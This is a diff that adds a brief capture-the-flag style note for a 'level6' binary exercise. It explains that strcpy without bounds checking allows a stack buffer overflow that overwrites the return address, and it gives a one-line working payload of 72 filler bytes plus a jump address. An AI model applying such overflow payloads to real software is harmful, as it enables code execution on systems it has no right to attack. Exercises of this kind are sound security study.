@@ -1,0 +1,8 @@
+The program uses strcpy which does not check buffer bounds so it’s
+ vulnerable to buffer overflow. This lets us overwrite return addresses on the stack
+
+*find func
+disass n
+
+*payload
+./level6 $(python -c "print 'a'*72 + '\x54\x84\x04\x08'")
